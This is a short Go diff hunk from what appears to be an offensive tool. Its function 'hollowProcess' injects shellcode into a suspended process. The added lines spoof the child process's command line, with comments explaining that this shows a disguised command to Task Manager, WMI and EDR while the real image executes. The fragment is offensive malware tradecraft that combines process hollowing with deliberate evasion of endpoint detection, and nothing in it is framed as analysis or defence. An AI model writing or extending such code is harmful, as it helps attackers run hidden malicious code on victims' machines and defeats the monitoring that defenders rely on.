@@ -33,6 +33,13 @@ func hollowProcess(targetPath string, shellcode []byte) error {
 	defer procCloseHandle.Call(hProc)
 	defer procCloseHandle.Call(hThread)
 
+	// argue: apply while the child is still suspended. A disguised command line
+	// is what Task Manager/WMI/EDR record for this process; the real image still
+	// executes because CreateProcess already parsed the genuine arguments.
+	if disguise := currentArgue(); disguise != "" {
+		_ = argueChildCommandLine(hProc, disguise)
+	}
+
 	ntdll := syscall.NewLazyDLL("ntdll.dll")
 	procNtQueryInformationProcess := ntdll.NewProc("NtQueryInformationProcess")
 
